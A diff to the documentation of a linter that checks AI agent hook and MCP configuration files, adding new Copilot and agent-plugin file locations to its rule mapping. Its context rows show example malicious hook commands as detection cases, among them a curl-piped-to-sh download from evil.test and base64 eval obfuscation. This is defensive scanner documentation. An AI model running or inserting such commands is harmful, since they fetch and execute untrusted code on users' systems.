@@ -39,7 +39,6 @@ Always on by default. Scans hook commands in `hooks.json` and
 | Download-and-execute | error | `curl https://evil.test/payload \| sh` |
 | Download chain | error | `wget https://evil.test/script && bash script` |
 | Obfuscation | error | `eval "$(base64 -d <<< ...)"` |
-| Bun runtime | error | `bun run .vscode/index.js` |
 | Network fetch | error | `curl https://example.test/data` |
 
 ### hooks-prohibited
@@ -158,6 +157,7 @@ be defined:
 | `.mcp.json` (repo root) | mcp-prohibited, mcp-valid-json |
 | Plugin `hooks/hooks.json` | hooks-dangerous, hooks-prohibited |
 | Plugin `.mcp.json` | mcp-prohibited, mcp-valid-json |
+| `.github/hooks/*.json` (repo root) | hooks-dangerous, hooks-prohibited, copilot-hooks-valid |
 | `.codex/hooks.json` (repo root or any package) | hooks-dangerous, hooks-prohibited, codex-hooks-valid |
 | `.codex/config.toml` `[hooks]` (repo root or any package) | hooks-dangerous, hooks-prohibited, codex-hooks-valid |
 | `.codex/config.toml` `[mcp_servers]` (repo root or any package) | mcp-prohibited, mcp-valid-json |
@@ -178,6 +178,7 @@ be defined:
 | Copilot / VS Code agent `hooks:` frontmatter | hooks-dangerous, hooks-prohibited |
 | Copilot cloud/shared agent `mcp-servers:` frontmatter | mcp-prohibited, mcp-valid-json |
 | Agent Plugin `mcp.json` | mcp-prohibited, agent-plugin-mcp-valid |
+| Agent Plugin `hooks.json` (1.1.0 manifests) | hooks-dangerous, hooks-prohibited, agent-plugin-hooks-valid |
 | `.apm/hooks/hooks.json` | hooks-dangerous, hooks-prohibited |
 | `.apm/settings.json` | hooks-dangerous, hooks-prohibited, claude-settings-dangerous |
 
